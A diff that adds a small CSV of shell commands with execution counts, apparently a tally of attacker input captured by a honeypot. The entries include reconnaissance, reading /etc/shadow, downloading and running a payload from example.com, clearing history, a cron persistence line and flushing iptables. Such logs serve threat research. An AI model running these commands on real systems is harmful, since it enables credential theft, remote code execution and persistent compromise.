@@ -1,0 +1,21 @@
+input,executions
+uname -a,1245
+cat /etc/passwd,987
+wget http://example.com/payload.sh,876
+ls -la,834
+cat /proc/cpuinfo,723
+free -m,689
+curl http://example.com/bot,634
+chmod 777 /tmp/payload.sh,578
+cd /tmp,534
+ps aux,498
+id,467
+whoami,423
+/tmp/payload.sh,398
+nproc,367
+cat /etc/shadow,312
+history -c,287
+crontab -l,265
+ifconfig,243
+echo "*/5 * * * * /tmp/bot" | crontab -,198
+iptables -F,176
